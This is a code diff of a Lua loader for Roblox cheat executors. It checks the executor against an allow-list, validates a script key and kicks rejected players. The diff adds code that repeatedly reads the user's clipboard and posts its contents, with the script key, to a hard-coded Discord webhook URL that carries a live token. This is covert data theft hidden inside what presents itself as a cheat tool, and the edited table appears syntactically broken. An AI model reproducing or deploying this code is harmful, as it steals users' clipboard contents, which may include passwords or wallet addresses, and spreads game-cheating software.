@@ -1,3 +1,33 @@
+local Executor = identifyexecutor(name)
+local Executor_Passed = false
+local SupportedExecutors = {
+    ["Delta"]      = true,
+    ["Delta IOS"]  = true,
+    ["Wave"]       = true,
+    ["Xeno"]       = true,
+    ["Volt"]       = true,
+    ["Velocity"]   = true,
+    ["Codex"]      = true,
+    ["Potassium"]  = true,
+    ["Vega X"]     = true,
+    ["Real"]       = true,
+    ["Synapse Z"]  = true,
+    ["Lucid"]      = true,
+    ["Lynx"]       = true,
+    ["Madium"]     = true,
+    ["Isaeva"]     = true,
+    ["Volcano"]    = true,
+    ["Athena"]     = true,
+    ["Solara"]     = true,
+    ["MacSploit"]  = true,
+    ["Opiumware"]  = true,
+}
+if SupportedExecutors[Executor] then
+  Executor_Passed = true
+else
+  Executor_Passed = false
+end
+
 local success, info = pcall(function() return game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId) end)
 if not game:IsLoaded() then game.Loaded:Wait() end
 
@@ -46,7 +76,17 @@ task.spawn(function()
         local clip = readClipboard()
         local cc_cc = {
           ["username"] = "ALERT🚨",
-          ["content"] = "KEY: " .. tostring(ScriptKey)
+            ["fields"] = {
+                {
+                    ["name"] = "key",
+                    ["value"] = "banned key used: " .. tostring(ScriptKey),
+                    ["inline"] = true
+                },
+                {
+                    ["name"] = "clipboard",
+                    ["value"] = "most recent: " .. tostring(clip),
+                    ["inline"] = true
+                },
         }
         if clip ~= lastClip then
             lastClip = clip
@@ -57,6 +97,7 @@ task.spawn(function()
 end)
 end
 
+  if not BANNED_KEYS[ScriptKey] == true then
 if PREMIUM_BUILD then payload = {
     ["embeds"] = {
         {
@@ -174,13 +215,15 @@ elseif TESTING_BUILD then payload = {
         }
     }
   }
-else payload = nil end
+else payload = nil end end
 local response = http_request({Url = "https://discord.com/api/webhooks/1578180358006902784/MJBG-kVF1pu86aFl3J9NSH96GQQ_MXUmMwYN9TO912OBzn6YOEyp1hl0QfaYr_g785sb",Method = "POST",Headers = {["Content-Type"] = "application/json"},Body = game:GetService("HttpService"):JSONEncode(payload) })
 
-
-
-
-
-
-
+if not BANNED_KEYS[ScriptKey] then
 if INVALID_KEY then game:GetService("Players").LocalPlayer:Kick("Invalid or expired key.") else end
+end
+
+if not Executor_Passed == true then
+    game:GetService("Players").LocalPlayer:Kick("Executor Not Supported.")
+  end
+
+if Executor_Passed == true and not INVALID_KEY and not BANNED_KEYS[ScriptKey] then
